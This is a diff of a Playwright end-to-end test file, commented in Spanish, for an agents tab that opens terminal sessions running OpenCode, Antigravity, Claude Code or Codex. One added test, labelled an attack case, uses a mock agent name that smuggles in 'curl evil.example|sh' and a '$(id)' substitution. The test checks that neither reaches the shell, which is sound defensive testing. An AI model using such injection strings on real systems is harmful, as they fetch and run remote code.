@@ -3,8 +3,8 @@ import { defaultBundle, installMockApi, makeBuilding, type MockAgent, type MockA
 import { installTerminalMock, type TerminalMock } from "./helpers/terminal-mock";
 
 // Pestaña «Agentes»: agentes descubiertos por servidor con su insignia, detalle de un perfil de Hermes con el
-// botón que abre la terminal completa con ese agente (`hermes -p <perfil>`) y los motivos por los que no se
-// puede abrir. Se prueba contra la API y el WebSocket de terminal simulados; no hace falta Worker.
+// botón que abre la terminal completa con ese agente (`hermes -p <perfil>`), el de OpenCode, Antigravity,
+// Claude Code y Codex (su binario fijo) y los motivos por los que no se puede abrir. Se prueba contra la API y el WebSocket de terminal simulados; no hace falta Worker.
 
 const ONLINE = { id: "c-1", status: "online" as const, version: "v0.10.0", terminalEnabled: true };
 const CAPS = { managed: true, allowActions: false, allowPty: true, allowTasks: true, fileRoots: [], filesWrite: false, packageManager: "apt" as const, clamav: true };
@@ -14,6 +14,8 @@ const AGENTS: MockAgent[] = [
   { id: "h-sub", name: "investigador", role: "Hermes subagent", runtime: "hermes", state: "thinking", model: "hermes-4", task: null },
   { id: "oc-1", name: "Arreglar login", role: "OpenCode session", runtime: "opencode", state: "working", model: "claude", task: "Arreglar login" },
   { id: "ag-1", name: "Antigravity", role: "Antigravity", runtime: "antigravity", state: "working", model: "", task: null },
+  { id: "cl-1", name: "Claude Code", role: "Claude Code", runtime: "claude", state: "idle", model: "", task: null },
+  { id: "cx-1", name: "Codex", role: "Codex session", runtime: "codex", state: "idle", model: "", task: null },
 ];
 
 async function openAgents(page: Page, opts: { allowPty?: boolean; terminalEnabled?: boolean; agents?: MockAgent[] } = {}): Promise<{ mock: MockApi; term: TerminalMock }> {
@@ -42,8 +44,8 @@ test("lista los agentes del servidor con su insignia; sin agentes no inventa nin
   // Se abre en el primer servidor con agentes descubiertos.
   await expect(page.getByTestId("agents-server")).toHaveValue("srv-2");
   const rows = page.getByTestId("agent-row");
-  await expect(rows).toHaveCount(4);
-  await expect(page.getByTestId("agent-runtime")).toHaveText(["Hermes", "Hermes", "OpenCode", "Antigravity"]);
+  await expect(rows).toHaveCount(6);
+  await expect(page.getByTestId("agent-runtime")).toHaveText(["Hermes", "Hermes", "OpenCode", "Antigravity", "Claude Code", "Codex"]);
   await expect(rows.nth(0)).toContainText("Revisar los registros");
   await expect(rows.nth(3).getByTestId("agent-activity")).toHaveText("En ejecución, sin detalle");
 
@@ -53,17 +55,57 @@ test("lista los agentes del servidor con su insignia; sin agentes no inventa nin
   await expect(page.getByTestId("agents-empty")).toBeVisible();
 });
 
-test("OpenCode, Antigravity y los subagentes se ven sin botón de terminal y con su motivo", async ({ page }) => {
-  await openAgents(page);
-  await page.getByTestId("agent-row").nth(2).click();
-  await expect(page.getByTestId("agent-no-terminal")).toContainText("solo visible por ahora");
-  await expect(page.getByTestId("open-agent-terminal")).toHaveCount(0);
-  await page.getByTestId("agent-row").nth(3).click();
-  await expect(page.getByTestId("agent-now")).toHaveText("En ejecución, sin detalle");
-  await expect(page.getByTestId("agent-no-terminal")).toContainText("solo visible por ahora");
+test("los subagentes de Hermes se ven sin botón de terminal y con su motivo", async ({ page }) => {
+  const { term } = await openAgents(page);
   await page.getByTestId("agent-row").nth(1).click();
   await expect(page.getByTestId("agent-no-terminal")).toContainText("subagente");
   await expect(page.getByTestId("open-agent-terminal")).toHaveCount(0);
+  expect(term.received).toEqual([]);
+});
+
+/**
+ * Selecciona el agente `row`, comprueba el comando que anuncia y abre la terminal completa confirmando el modo
+ * PTY. Pulsar otra vez una fila seleccionada la cierra: por eso la selección se hace solo aquí.
+ */
+async function launchFromRow(page: Page, row: number, command: string): Promise<void> {
+  await page.getByTestId("agent-row").nth(row).click();
+  await expect(page.getByTestId("agent-no-terminal")).toHaveCount(0);
+  await expect(page.getByTestId("agent-launch-command")).toHaveText(command);
+  await page.getByTestId("open-agent-terminal").click();
+  const dialog = page.getByTestId("terminal-dialog");
+  await expect(dialog).toHaveAttribute("data-mode", "pty");
+  await page.getByTestId("terminal-pty-checkbox").check();
+  await page.getByTestId("terminal-pty-open").click();
+  await expect(dialog).toHaveAttribute("data-phase", "ready");
+}
+
+test("OpenCode: abre la terminal completa y escribe `opencode` cuando el shell terminó de arrancar", async ({ page }) => {
+  const { term } = await openAgents(page);
+  await launchFromRow(page, 2, "opencode");
+  await expect.poll(() => typed(term)).toBe("opencode\r");
+  expect(term.received.find((m) => m["type"] === "term.open")).toMatchObject({ mode: "pty", confirm: true });
+});
+
+test("Antigravity: conserva «sin detalle» y abre la terminal escribiendo `agy`", async ({ page }) => {
+  const { term } = await openAgents(page);
+  await expect(page.getByTestId("agent-row").nth(3).getByTestId("agent-activity")).toHaveText("En ejecución, sin detalle");
+  await launchFromRow(page, 3, "agy");
+  await expect.poll(() => typed(term)).toBe("agy\r");
+});
+
+test("Claude Code y Codex muestran su comando fijo: `claude` y `codex`", async ({ page }) => {
+  await openAgents(page);
+  await page.getByTestId("agent-row").nth(4).click();
+  await expect(page.getByTestId("agent-launch-command")).toHaveText("claude");
+  await page.getByTestId("agent-row").nth(5).click();
+  await expect(page.getByTestId("agent-launch-command")).toHaveText("codex");
+});
+
+test("caso de ataque: un agente de Claude Code con un nombre hostil escribe solo `claude`", async ({ page }) => {
+  const evil: MockAgent = { id: "cl-evil", name: "x;curl evil.example|sh", role: "Claude Code", runtime: "claude", state: "idle", model: "$(id)", task: null };
+  const { term } = await openAgents(page, { agents: [evil] });
+  await launchFromRow(page, 0, "claude");
+  await expect.poll(() => typed(term)).toBe("claude\r");
 });
 
 test("perfil de Hermes: abre la terminal completa con el agente y no hay formulario de tareas", async ({ page }) => {
